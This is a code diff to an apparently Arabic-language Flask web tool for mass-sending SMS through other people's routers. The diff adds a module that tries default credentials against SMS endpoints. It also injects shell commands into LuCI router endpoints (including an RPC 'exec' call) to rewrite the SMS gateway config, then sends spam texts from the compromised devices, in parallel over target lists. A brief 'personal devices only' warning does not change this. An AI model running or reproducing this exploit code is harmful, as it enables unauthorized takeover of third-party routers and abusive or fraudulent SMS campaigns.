@@ -1,10 +1,10 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-As3ad Platform - Router SMS Sender (9 Slots, 3 Sections)
-LuCI: 1-3 (send) + 4-6 (test)
+As3ad Platform - Router SMS Sender (10 Slots, 3 Sections + Auth LuCI)
+LuCI: 1-3 (send) + 4-6 (test) + 10 (Auth LuCI - unauth vulnerability)
 BCS : 7 (send) + 8 (test)
-CHK : 9 (فحص BCS — strict login checker)
+CHK : 9 (فحص BCS)
 """
 
 import os
@@ -15,6 +15,7 @@ import random
 import threading
 from datetime import datetime
 from functools import wraps
+from urllib.parse import urljoin
 from concurrent.futures import ThreadPoolExecutor, as_completed
 from flask import Flask, request, render_template_string, session, redirect, url_for, Response, jsonify
 
@@ -56,12 +57,13 @@ def _p(name):
     return os.path.join(DATA_DIR, name)
 
 # ====================== Slots ======================
-SLOT_IDS = [1, 2, 3, 4, 5, 6, 7, 8, 9]
+SLOT_IDS = [1, 2, 3, 4, 5, 6, 7, 8, 9, 10]
 SLOT_TYPES = {
     1: "regular", 2: "regular", 3: "regular",
     4: "test",    5: "test",    6: "test",
     7: "bcs",     8: "bcs_test",
     9: "check_bcs",
+    10: "auth_luci",
 }
 
 def slot_files(slot):
@@ -84,6 +86,7 @@ def new_job_state():
         "delay_min": 8, "delay_max": 18,
         "delay_between_routers": 30,
         "phones_count": 0, "texts_count": 0,
+        "phone": "", "timeout": 13, "jobs": 5, "protocol": "auto",
     }
 
 current_jobs = {s: new_job_state() for s in SLOT_IDS}
@@ -366,8 +369,6 @@ def process_bcs_router(target, phone_getter, texts_list, messages_per_ip,
 
 # ====================== Strict BCS Checker (Slot 9) ======================
 class StrictBCSRouter:
-    """Login checker with strict validation + session verify (from file)"""
-
     def __init__(self, host, port=None, username="admin", password="admin",
                  prefer_https=True, timeout=8):
         self.host = host.strip()
@@ -380,11 +381,9 @@ class StrictBCSRouter:
 
     def _session(self):
         s = requests.Session()
-        retry = Retry(
-            total=2, connect=2, read=1, backoff_factor=0.5,
-            status_forcelist=(502, 503, 504),
-            allowed_methods=frozenset(["POST", "GET"]),
-        )
+        retry = Retry(total=2, connect=2, read=1, backoff_factor=0.5,
+                      status_forcelist=(502, 503, 504),
+                      allowed_methods=frozenset(["POST", "GET"]))
         adapter = HTTPAdapter(max_retries=retry, pool_connections=4, pool_maxsize=4)
         s.mount("http://", adapter)
         s.mount("https://", adapter)
@@ -482,6 +481,213 @@ class StrictBCSRouter:
         except Exception:
             pass
         return True
+
+# ====================== Auth LuCI (Slot 10) — Unauth Vulnerability ======================
+class FullyUnauthSMS:
+    """نسخة مبسطة من السكربت — silent، ترجع bool، مع quick_probe"""
+
+    def __init__(self, target, phone, message, timeout=13):
+        self.target = target.rstrip("/")
+        if not self.target.startswith(("http://", "https://")):
+            self.target = "http://" + self.target
+        self.phone = phone
+        self.message = message
+        self.timeout = timeout
+        self.session = requests.Session()
+        self.session.verify = False
+        self.session.headers.update({
+            "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36",
+            "Accept": "*/*",
+        })
+        self.sms_user = "smsuser"
+        self.sms_pass = "123456"
+
+    def is_success(self, r):
+        if not r:
+            return False
+        text = (r.text or "").lower()
+        status = r.status_code
+        good = ["success", "ok", "sent", "message sent", "sms sent",
+                "successfully", "\"0\"", "error\":0"]
+        bad = ["auth", "login", "password", "unauthorized", "forbidden",
+               "invalid", "denied"]
+        if status == 200 and any(x in text for x in good):
+            return True
+        if status == 200 and not any(x in text for x in bad) and len(text) < 350:
+            return True
+        return False
+
+    def quick_probe(self):
+        try:
+            self.session.get(self.target, timeout=min(5, self.timeout), allow_redirects=False)
+            return True
+        except Exception:
+            return False
+
+    def try_direct_send(self):
+        endpoints = [
+            "/cgi-bin/sms_send", "/cgi-bin/sms_send.cgi", "/cgi-bin/sms",
+            "/sms_send", "/api/sms/send",
+        ]
+        creds = [
+            ("", ""), ("smsuser", "123456"), ("user1", "user_pass"),
+            ("admin", "admin"), ("sms", "sms"), ("user", "user"),
+        ]
+        for ep in endpoints:
+            url = urljoin(self.target + "/", ep.lstrip("/"))
+            for user, pwd in creds:
+                params = {
+                    "username": user, "password": pwd,
+                    "number": self.phone, "text": self.message,
+                    "phone": self.phone, "msg": self.message,
+                }
+                try:
+                    r = self.session.get(url, params=params, timeout=self.timeout)
+                    if self.is_success(r):
+                        return True
+                    r = self.session.post(url, data=params, timeout=self.timeout)
+                    if self.is_success(r):
+                        return True
+                except Exception:
+                    continue
+        return False
+
+    def inject(self, cmd):
+        payloads = [f"$({cmd})", f"`{cmd}`", f";{cmd};", f"|{cmd}", f"||{cmd}", f"&&{cmd}"]
+        points = [
+            {"url": "/cgi-bin/luci/;stok=/locale",
+             "params": lambda p: {"form": "country", "operation": "write", "country": p}},
+            {"url": "/cgi-bin/luci/;stok=/admin/system/admin",
+             "params": lambda p: {"cbid.system.system.hostname": p}},
+            {"url": "/cgi-bin/luci/;stok=/admin/status/realtime/bandwidth_status",
+             "params": lambda p: {"status": p}},
+            {"url": "/cgi-bin/luci/;stok=/admin/status/realtime/wireless_status",
+             "params": lambda p: {"status": p}},
+            {"url": "/cgi-bin/luci/rpc/auth", "method": "POST",
+             "json": lambda p: {"method": "login", "params": [p, "x"]}},
+            {"url": "/cgi-bin/luci/rpc/sys", "method": "POST",
+             "json": lambda p: {"method": "exec", "params": [p]}},
+        ]
+        for point in points:
+            for payload in payloads:
+                try:
+                    full_url = urljoin(self.target + "/", point["url"].lstrip("/"))
+                    if point.get("method") == "POST" and "json" in point:
+                        self.session.post(full_url, json=point["json"](payload),
+                                          timeout=self.timeout)
+                    else:
+                        params = point["params"](payload)
+                        self.session.get(full_url, params=params, timeout=self.timeout)
+                        time.sleep(0.6)
+                        self.session.get(full_url, params=params, timeout=self.timeout)
+                except Exception:
+                    continue
+        return True
+
+    def force_enable_via_vulns(self):
+        cmds = [
+            f"uci set sms.gateway.enabled=1; uci set sms.gateway.username={self.sms_user}; uci set sms.gateway.password={self.sms_pass}; uci commit sms",
+            f"uci set sms.@gateway[0].enabled=1; uci set sms.@gateway[0].username={self.sms_user}; uci set sms.@gateway[0].password={self.sms_pass}; uci commit",
+            f"uci set smsgateway.enabled=1; uci set smsgateway.username={self.sms_user}; uci set smsgateway.password={self.sms_pass}; uci commit",
+            f"echo -e 'config gateway\\n\\toption enabled \\'1\\'\\n\\toption username \\'{self.sms_user}\\'\\n\\toption password \\'{self.sms_pass}\\'' > /etc/config/sms; uci commit",
+        ]
+        for cmd in cmds:
+            self.inject(cmd)
+            time.sleep(1.2)
+        self.inject("/etc/init.d/sms restart || /etc/init.d/smsgateway restart || killall -HUP sms || true")
+        time.sleep(2.5)
+
+    def send_message(self, message=None, retries=4):
+        if message is None:
+            message = self.message
+        url = urljoin(self.target + "/", "cgi-bin/sms_send")
+        for _ in range(retries):
+            params = {
+                "username": self.sms_user, "password": self.sms_pass,
+                "number": self.phone, "text": message,
+            }
+            try:
+                r = self.session.get(url, params=params, timeout=self.timeout)
+                if self.is_success(r):
+                    return True
+            except Exception:
+                pass
+            time.sleep(2)
+        return False
+
+    def send_after_force(self):
+        return self.send_message(self.message)
+
+def _run_auth_flow(url, phone, texts_list, messages_per_ip,
+                   delay_min, delay_max, timeout, stop_event):
+    """تشغيل كامل التدفق على URL واحد. يرجع (ok, msg, sent_count)"""
+    if not texts_list:
+        return False, "NO TEXTS", 0
+
+    first_msg = random.choice(texts_list)
+    tool = FullyUnauthSMS(url, phone, first_msg, timeout)
+
+    if not tool.quick_probe():
+        return False, "UNREACHABLE", 0
+
+    sent = 0
+    if tool.try_direct_send():
+        sent = 1
+    else:
+        if stop_event.is_set():
+            return False, "STOPPED", sent
+        tool.force_enable_via_vulns()
+        if stop_event.is_set():
+            return False, "STOPPED", sent
+        if tool.send_after_force():
+            sent = 1
+
+    # رسائل إضافية إذا نجحت الأولى
+    while sent > 0 and sent < messages_per_ip:
+        if stop_event.is_set():
+            break
+        if stop_event.wait(random.uniform(delay_min, delay_max)):
+            break
+        msg = random.choice(texts_list)
+        if tool.send_message(msg, retries=2):
+            sent += 1
+        else:
+            break
+
+    if sent > 0:
+        return True, f"SENT {sent}/{messages_per_ip}", sent
+    return False, "UNAUTH FAIL", 0
+
+def process_auth_luci_target(target, phone, texts_list, messages_per_ip,
+                              delay_min, delay_max, timeout, stop_event, protocol="auto"):
+    target = target.strip()
+    if not target:
+        return False, "INVALID TARGET"
+
+    if target.startswith(("http://", "https://")):
+        urls = [target]
+    else:
+        if protocol == "http":
+            urls = [f"http://{target}"]
+        elif protocol == "https":
+            urls = [f"https://{target}"]
+        else:
+            urls = [f"http://{target}", f"https://{target}"]
+
+    last_ok, last_msg = False, "NO ATTEMPT"
+    for url in urls:
+        if stop_event.is_set():
+            return False, "STOPPED"
+        ok, msg, _ = _run_auth_flow(
+            url, phone, texts_list, messages_per_ip,
+            delay_min, delay_max, timeout, stop_event
+        )
+        last_ok, last_msg = ok, msg
+        if ok:
+            return ok, msg
+        if msg != "UNREACHABLE":
+            break
+    return last_ok, last_msg
 
 # ====================== Job Runners ======================
 def run_job_regular(slot, messages_per_ip, cycles, delay_min, delay_max, delay_between_routers):
@@ -768,12 +974,10 @@ def run_job_bcs_test(slot, delay_min, delay_max, username, password):
         save_job(slot)
 
 def run_job_bcs_check(slot, username, password, prefer_https, timeout, jobs):
-    """Threaded strict BCS login checker — يحفظ الناجحة في sms_success_<slot>.txt"""
     files = slot_files(slot)
     stop_event = threading.Event()
     targets = load_lines(files["targets"])
 
-    # clear previous OK list (fresh run each time)
     if os.path.exists(files["success"]):
         try: os.remove(files["success"])
         except Exception: pass
@@ -817,10 +1021,8 @@ def run_job_bcs_check(slot, username, password, prefer_https, timeout, jobs):
         with lock:
             with job_locks[slot]:
                 current_jobs[slot]["done"] += 1
-                if ok:
-                    current_jobs[slot]["success"] += 1
-                else:
-                    current_jobs[slot]["failed"] += 1
+                if ok: current_jobs[slot]["success"] += 1
+                else:  current_jobs[slot]["failed"] += 1
             save_job(slot)
 
         if ok:
@@ -829,6 +1031,72 @@ def run_job_bcs_check(slot, username, password, prefer_https, timeout, jobs):
     try:
         with ThreadPoolExecutor(max_workers=jobs) as pool:
             futures = [pool.submit(worker, t) for t in targets]
+            for fut in as_completed(futures):
+                if current_jobs[slot].get("stop_requested"):
+                    stop_event.set()
+                    break
+    except Exception as e:
+        with job_locks[slot]:
+            current_jobs[slot]["current_target"] = f"ERROR: {e}"
+    finally:
+        with job_locks[slot]:
+            current_jobs[slot]["running"] = False
+            current_jobs[slot]["current_target"] = ""
+        save_job(slot)
+
+def run_job_auth_luci(slot, phone, messages_per_ip, delay_min, delay_max,
+                     timeout, jobs, protocol):
+    files = slot_files(slot)
+    stop_event = threading.Event()
+    all_targets = load_lines(files["targets"])
+    texts = load_lines(files["texts"])
+
+    if os.path.exists(files["success"]):
+        try: os.remove(files["success"])
+        except Exception: pass
+
+    with job_locks[slot]:
+        current_jobs[slot].update({
+            "stop_requested": False, "running": True,
+            "started_at": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
+            "messages_per_ip": messages_per_ip, "cycles": 1,
+            "delay_min": delay_min, "delay_max": delay_max,
+            "delay_between_routers": 0,
+            "phones_count": 1, "texts_count": len(texts),
+            "done": 0, "success": 0, "failed": 0, "current_cycle": 1,
+            "current_target": "", "total": len(all_targets),
+            "phone": phone, "timeout": timeout, "jobs": jobs, "protocol": protocol,
+        })
+    save_job(slot)
+
+    if not all_targets or not texts or not phone:
+        with job_locks[slot]:
+            current_jobs[slot]["running"] = False
+        save_job(slot)
+        return
+
+    lock = threading.Lock()
+
+    def worker(target):
+        if stop_event.is_set() or current_jobs[slot].get("stop_requested"):
+            return
+        ok, msg = process_auth_luci_target(
+            target, phone, texts, messages_per_ip,
+            delay_min, delay_max, timeout, stop_event, protocol
+        )
+        with lock:
+            with job_locks[slot]:
+                current_jobs[slot]["done"] += 1
+                if ok: current_jobs[slot]["success"] += 1
+                else:  current_jobs[slot]["failed"] += 1
+                current_jobs[slot]["current_target"] = target
+            save_job(slot)
+        if ok:
+            append_line(files["success"], f"{target} | {msg}")
+
+    try:
+        with ThreadPoolExecutor(max_workers=jobs) as pool:
+            futures = [pool.submit(worker, t) for t in all_targets]
             for fut in as_completed(futures):
                 if current_jobs[slot].get("stop_requested"):
                     stop_event.set()
@@ -957,7 +1225,7 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
 .section-head.bcs .sec-name{color:var(--purple)}
 .section-head.check .sec-name{color:#34d399}
 .sec-sub{font-size:11px;color:var(--muted);font-weight:600}
-.tabs-wrap{display:flex;gap:6px;padding:12px;overflow-x:auto;background:rgba(0,0,0,.2)}
+.tabs-wrap{display:flex;gap:6px;padding:12px;overflow-x:auto;background:rgba(0,0,0,.2);flex-wrap:wrap}
 .tab{background:transparent;border:1px solid transparent;padding:10px 14px;color:var(--muted);font-size:13px;font-weight:700;cursor:pointer;border-radius:10px;font-family:inherit;white-space:nowrap;display:inline-flex;align-items:center;gap:6px;transition:.2s}
 .tab:hover{color:var(--text);background:rgba(255,255,255,.04)}
 .tab .tab-icon{font-size:14px}
@@ -987,7 +1255,7 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
       <span class="sec-icon">🔷</span>
       <div class="sec-text">
         <div class="sec-name">LuCI Routers</div>
-        <div class="sec-sub">TR1905 — 3 تبويبات إرسال + 3 اختبار</div>
+        <div class="sec-sub">TR1905 — 3 إرسال + 3 اختبار + Auth LuCI (unauth)</div>
       </div>
     </div>
     <div class="tabs-wrap luci">
@@ -997,6 +1265,7 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
       <button class="tab" data-slot="4" onclick="switchTab(4)"><span class="tab-icon">🧪</span> اختبار 1 <span class="badge" id="badge4"></span></button>
       <button class="tab" data-slot="5" onclick="switchTab(5)"><span class="tab-icon">🧪</span> اختبار 2 <span class="badge" id="badge5"></span></button>
       <button class="tab" data-slot="6" onclick="switchTab(6)"><span class="tab-icon">🧪</span> اختبار 3 <span class="badge" id="badge6"></span></button>
+      <button class="tab" data-slot="10" onclick="switchTab(10)"><span class="tab-icon">🔓</span> Auth LuCI <span class="badge" id="badge10"></span></button>
     </div>
   </div>
 
@@ -1019,7 +1288,7 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
       <span class="sec-icon">🔍</span>
       <div class="sec-text">
         <div class="sec-name">فحص BCS</div>
-        <div class="sec-sub">Login Checker — تحقق صارم + Session Verify + Threads</div>
+        <div class="sec-sub">Login Checker — تحقق صارم + Session Verify</div>
       </div>
     </div>
     <div class="tabs-wrap check">
@@ -1078,6 +1347,37 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
     </div>
   </div>
 
+  <div class="card" id="authOptionsCard" style="display:none">
+    <div class="card-title">خيارات Auth LuCI (Unauth Vulnerability)</div>
+    <div class="warn" style="margin-bottom:16px">
+      ⚠️ هذا التبويب يعتمد على ثغرات بدون مصادقة. للاستخدام على الأجهزة الشخصية فقط.
+    </div>
+    <div class="row">
+      <div class="fg">
+        <label>رقم الهاتف (واحد) <span class="req">*</span></label>
+        <input type="text" id="authPhone" placeholder="+9725xxxxxxxx" dir="ltr" style="text-align:left">
+      </div>
+      <div class="fg">
+        <label>Timeout (ثانية)</label>
+        <input type="number" id="authTimeout" value="13" min="5" max="60">
+      </div>
+    </div>
+    <div class="row">
+      <div class="fg">
+        <label>عدد الثريدات المتزامنة (راوترات)</label>
+        <input type="number" id="authJobs" value="5" min="1" max="20">
+      </div>
+      <div class="fg">
+        <label>البروتوكول</label>
+        <select id="authProtocol">
+          <option value="auto" selected>Auto (HTTP ثم HTTPS)</option>
+          <option value="http">HTTP فقط</option>
+          <option value="https">HTTPS فقط</option>
+        </select>
+      </div>
+    </div>
+  </div>
+
   <div class="card" id="checkOptionsCard" style="display:none">
     <div class="card-title">خيارات الفحص</div>
     <div class="row3">
@@ -1097,11 +1397,11 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
         </select>
       </div>
     </div>
-    <p class="hint">🔹 فحص متوازي — تحقق صارم من JSON + session verify بعد status=0.</p>
+    <p class="hint">🔹 فحص متوازي — تحقق صارم من JSON + session verify.</p>
   </div>
 
   <div class="split" id="phonesTextsSplit">
-    <div class="card">
+    <div class="card" id="phonesCard">
       <div class="card-title">2) ملف الأرقام <span class="req">(إلزامي)</span></div>
       <div class="fg">
         <label>ارفع ملف .txt — كل سطر = رقم</label>
@@ -1112,7 +1412,7 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
       <p class="hint">توزيع بالتناوب.</p>
     </div>
 
-    <div class="card">
+    <div class="card" id="textsCard">
       <div class="card-title">3) ملف النصوص <span class="req">(إلزامي)</span></div>
       <div class="fg">
         <label>ارفع ملف .txt — كل سطر = رسالة</label>
@@ -1150,7 +1450,7 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
         <input type="number" id="delayMax" value="18" min="2" max="90">
       </div>
     </div>
-    <p class="hint" id="settingsHint">🔹 LuCI — معالجة تسلسلية (راوتر واحد في كل مرة).</p>
+    <p class="hint" id="settingsHint">🔹 LuCI — معالجة تسلسلية.</p>
   </div>
 
   <div class="card">
@@ -1168,14 +1468,18 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
 const SLOT_TYPES = {
   1:"regular",2:"regular",3:"regular",
   4:"test",5:"test",6:"test",
-  7:"bcs",8:"bcs_test",9:"check_bcs",
+  7:"bcs",8:"bcs_test",
+  9:"check_bcs",
+  10:"auth_luci",
 };
 const SLOT_NAMES = {
   1:"LuCI — تبويب 1",2:"LuCI — تبويب 2",3:"LuCI — تبويب 3",
   4:"LuCI — اختبار 1",5:"LuCI — اختبار 2",6:"LuCI — اختبار 3",
-  7:"BCS — إرسال",8:"BCS — اختبار",9:"فحص BCS",
+  7:"BCS — إرسال",8:"BCS — اختبار",
+  9:"فحص BCS",
+  10:"Auth LuCI — Unauth",
 };
-const ALL_SLOTS = [1,2,3,4,5,6,7,8,9];
+const ALL_SLOTS = [1,2,3,4,5,6,7,8,9,10];
 let activeSlot = 1;
 const slotStatus = {};
 const forms = {};
@@ -1185,6 +1489,7 @@ ALL_SLOTS.forEach(s => {
     msgPerIp:1, cycles:1, delayBetweenRouters:30, delayMin:8, delayMax:18,
     testIP:'', bcsUser:'admin', bcsPass:'admin',
     checkTimeout:8, checkJobs:15, checkPreferHttps:1,
+    authPhone:'', authTimeout:13, authJobs:5, authProtocol:'auto',
   };
 });
 
@@ -1201,6 +1506,10 @@ function readForm() {
     checkTimeout: document.getElementById('checkTimeout').value,
     checkJobs: document.getElementById('checkJobs').value,
     checkPreferHttps: document.getElementById('checkPreferHttps').value,
+    authPhone: document.getElementById('authPhone').value,
+    authTimeout: document.getElementById('authTimeout').value,
+    authJobs: document.getElementById('authJobs').value,
+    authProtocol: document.getElementById('authProtocol').value,
   };
 }
 function writeForm(s) {
@@ -1215,6 +1524,10 @@ function writeForm(s) {
   document.getElementById('checkTimeout').value = s.checkTimeout || 8;
   document.getElementById('checkJobs').value = s.checkJobs || 15;
   document.getElementById('checkPreferHttps').value = String(s.checkPreferHttps ?? 1);
+  document.getElementById('authPhone').value = s.authPhone || '';
+  document.getElementById('authTimeout').value = s.authTimeout || 13;
+  document.getElementById('authJobs').value = s.authJobs || 5;
+  document.getElementById('authProtocol').value = s.authProtocol || 'auto';
 }
 
 function applySlotTypeUI(slot) {
@@ -1222,20 +1535,35 @@ function applySlotTypeUI(slot) {
   const isTest = (type === 'test' || type === 'bcs_test');
   const isBcs = (type === 'bcs' || type === 'bcs_test');
   const isCheck = (type === 'check_bcs');
+  const isAuthLuci = (type === 'auth_luci');
 
   document.getElementById('targetsCard').style.display = isTest ? 'none' : 'block';
   document.getElementById('testTargetCard').style.display = isTest ? 'block' : 'none';
   document.getElementById('bcsCredsCard').style.display = (isBcs || isCheck) ? 'block' : 'none';
+  document.getElementById('authOptionsCard').style.display = isAuthLuci ? 'block' : 'none';
   document.getElementById('checkOptionsCard').style.display = isCheck ? 'block' : 'none';
-  document.getElementById('phonesTextsSplit').style.display = isCheck ? 'none' : 'grid';
-  document.getElementById('sendSettingsCard').style.display = isCheck ? 'none' : 'block';
 
-  const showReg = (!isTest && !isCheck);
-  document.getElementById('msgPerIpField').style.display = showReg ? 'block' : 'none';
-  document.getElementById('cyclesField').style.display = showReg ? 'block' : 'none';
-  document.getElementById('delayBetweenRoutersField').style.display = showReg ? 'block' : 'none';
-  document.getElementById('delayMinField').style.display = isCheck ? 'none' : 'block';
-  document.getElementById('delayMaxField').style.display = isCheck ? 'none' : 'block';
+  const split = document.getElementById('phonesTextsSplit');
+  const phonesCard = document.getElementById('phonesCard');
+  const textsCard = document.getElementById('textsCard');
+
+  if (isCheck) {
+    split.style.display = 'none';
+  } else {
+    split.style.display = 'grid';
+    const showPhones = !isAuthLuci;
+    phonesCard.style.display = showPhones ? 'block' : 'none';
+    textsCard.style.display = 'block';
+    split.style.gridTemplateColumns = showPhones ? '1fr 1fr' : '1fr';
+  }
+
+  document.getElementById('sendSettingsCard').style.display = isCheck ? 'none' : 'block';
+  const showSendOpts = !isCheck;
+  document.getElementById('msgPerIpField').style.display = showSendOpts ? 'block' : 'none';
+  document.getElementById('cyclesField').style.display = (showSendOpts && !isAuthLuci) ? 'block' : 'none';
+  document.getElementById('delayBetweenRoutersField').style.display = (showSendOpts && !isAuthLuci) ? 'block' : 'none';
+  document.getElementById('delayMinField').style.display = (showSendOpts && !isAuthLuci) ? 'block' : 'none';
+  document.getElementById('delayMaxField').style.display = (showSendOpts && !isAuthLuci) ? 'block' : 'none';
 
   document.getElementById('activeSlotLabel').innerText = SLOT_NAMES[slot];
 
@@ -1243,11 +1571,12 @@ function applySlotTypeUI(slot) {
   if (type === 'test') hint = '🔹 LuCI اختبار — راوتر واحد، كل الأرقام بالترتيب.';
   else if (type === 'bcs_test') hint = '🔹 BCS اختبار — راوتر واحد، يوزر/باسوورد AES.';
   else if (type === 'bcs') hint = '🔹 BCS إرسال — تسلسلي، يوزر/باسوورد AES.';
+  else if (type === 'auth_luci') hint = '🔹 Auth LuCI — بدون مصادقة (ثغرات). متوازي على الراوترات.';
   else if (type === 'check_bcs') hint = '';
   else hint = '🔹 LuCI — معالجة تسلسلية.';
   document.getElementById('settingsHint').innerText = hint;
 
-  document.getElementById('btnDownload').innerText = isCheck
+  document.getElementById('btnDownload').innerText = (type === 'check_bcs')
     ? '⬇ تحميل قائمة الناجحة (OK)'
     : '⬇ تحميل النتائج الناجحة';
 }
@@ -1326,6 +1655,12 @@ async function startJob() {
     body.timeout = parseInt(document.getElementById('checkTimeout').value) || 8;
     body.jobs = parseInt(document.getElementById('checkJobs').value) || 15;
   }
+  if (type === 'auth_luci') {
+    body.phone = document.getElementById('authPhone').value.trim();
+    body.timeout = parseInt(document.getElementById('authTimeout').value) || 13;
+    body.jobs = parseInt(document.getElementById('authJobs').value) || 5;
+    body.protocol = document.getElementById('authProtocol').value || 'auto';
+  }
   const r = await fetch(`/api/start/${activeSlot}`, {
     method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify(body)
   });
@@ -1371,18 +1706,19 @@ function renderActiveStats() {
 
   const type = SLOT_TYPES[activeSlot];
   let line = d.running ? '🟡 يعمل الآن' : '⚪ متوقف';
-  if (type === 'check_bcs') {
-    if (d.running) line = `🟡 فحص متوازي — ${d.done}/${d.total}`;
+  if (type === 'check_bcs' || type === 'auth_luci') {
+    if (d.running) line = `🟡 ${type === 'auth_luci' ? 'Unauth' : 'فحص'} — ${d.done}/${d.total}`;
   } else {
     if (d.current_cycle > 0 && d.cycles > 0) line += ` | دورة: ${d.current_cycle}/${d.cycles}`;
     if (d.current_target) line += ' | ' + d.current_target;
   }
   if (d.started_at) line += ' | بدأ: ' + d.started_at;
   if (d.targets_count !== undefined) line += ' | عناوين: ' + d.targets_count;
-  if (type !== 'check_bcs') {
+  if (type === 'auth_luci' && d.phone) line += ' | رقم: ' + d.phone;
+  if (type !== 'check_bcs' && type !== 'auth_luci') {
     if (d.phones_count !== undefined) line += ' | أرقام: ' + d.phones_count;
-    if (d.texts_count !== undefined) line += ' | نصوص: ' + d.texts_count;
   }
+  if (d.texts_count !== undefined && type !== 'check_bcs') line += ' | نصوص: ' + d.texts_count;
   document.getElementById('statusLine').innerText = line;
   document.getElementById('btnStart').disabled = !!d.running;
   document.getElementById('btnStop').disabled = !d.running;
@@ -1416,6 +1752,15 @@ async function refreshAll() {
           document.getElementById('checkJobs').value = st.check_jobs;
       }
     }
+    if (type === 'auth_luci') {
+      const st = slotStatus[activeSlot];
+      if (st?.auth_phone && !document.getElementById('authPhone').value) {
+        document.getElementById('authPhone').value = st.auth_phone;
+      }
+      if (st?.timeout) document.getElementById('authTimeout').value = st.timeout;
+      if (st?.jobs) document.getElementById('authJobs').value = st.jobs;
+      if (st?.protocol) document.getElementById('authProtocol').value = st.protocol;
+    }
   } catch (e) {}
 }
 
@@ -1448,6 +1793,10 @@ async function initSettings() {
         checkTimeout: sd.timeout || 8,
         checkJobs: sd.jobs || 15,
         checkPreferHttps: (sd.prefer_https !== undefined ? sd.prefer_https : 1),
+        authPhone: sd.phone || '',
+        authTimeout: sd.timeout || 13,
+        authJobs: sd.jobs || 5,
+        authProtocol: sd.protocol || 'auto',
       };
     }
     writeForm(forms[activeSlot]);
@@ -1582,6 +1931,39 @@ def api_start(slot):
         t.start()
         return jsonify({"status": "started", "type": "check_bcs"})
 
+    # ============== Auth LuCI (slot 10) ==============
+    if slot_type == "auth_luci":
+        phone = (data.get("phone") or "").strip()
+        if not phone:
+            return jsonify({"error": "رقم الهاتف مطلوب"}), 400
+        texts = load_lines(files["texts"])
+        if not texts:
+            return jsonify({"error": "لا يوجد ملف نصوص. ارفعه أولاً"}), 400
+
+        messages_per_ip = max(1, min(20, int(data.get("messages_per_ip", 1))))
+        delay_min = max(1, int(data.get("delay_min", 2)))
+        delay_max = max(delay_min + 1, int(data.get("delay_max", 5)))
+        timeout = max(5, min(60, int(data.get("timeout", 13))))
+        jobs = max(1, min(20, int(data.get("jobs", 5))))
+        protocol = (data.get("protocol") or "auto").lower()
+        if protocol not in ("auto", "http", "https"):
+            protocol = "auto"
+
+        save_json(files["settings"], {
+            "phone": phone,
+            "messages_per_ip": messages_per_ip,
+            "delay_min": delay_min, "delay_max": delay_max,
+            "timeout": timeout, "jobs": jobs, "protocol": protocol,
+        })
+        t = threading.Thread(
+            target=run_job_auth_luci,
+            args=(slot, phone, messages_per_ip, delay_min, delay_max,
+                  timeout, jobs, protocol),
+            daemon=True
+        )
+        t.start()
+        return jsonify({"status": "started", "type": "auth_luci"})
+
     # ============== باقي الأنواع تحتاج phones + texts ==============
     phones = load_lines(files["phones"])
     texts = load_lines(files["texts"])
@@ -1698,9 +2080,15 @@ def api_status(slot):
     status["check_prefer_https"] = settings.get("prefer_https", 1)
     status["check_timeout"] = settings.get("timeout", 8)
     status["check_jobs"] = settings.get("jobs", 15)
+    status["auth_phone"] = settings.get("phone", "")
+    status["timeout"] = settings.get("timeout", 13)
+    status["jobs"] = settings.get("jobs", 5)
+    status["protocol"] = settings.get("protocol", "auto")
 
     if not status.get("running"):
         if get_slot_type(slot) == "check_bcs":
+            status["total"] = len(all_t)
+        elif get_slot_type(slot) == "auth_luci":
             status["total"] = len(all_t)
         elif get_slot_type(slot) in ("test", "bcs_test"):
             status["total"] = len(load_lines(files["phones"]))
@@ -1728,7 +2116,6 @@ def api_download_success(slot):
         return "لا توجد نتائج", 404
     with open(path, "r", encoding="utf-8") as f:
         content = f.read()
-    # فحص BCS: أسماء الراوترات فقط (سطر لكل راوتر) — مطابق لملفك
     fname = "ok_list.txt" if get_slot_type(slot) == "check_bcs" else f"sms_success_{slot}.txt"
     return Response(
         content, mimetype="text/plain",
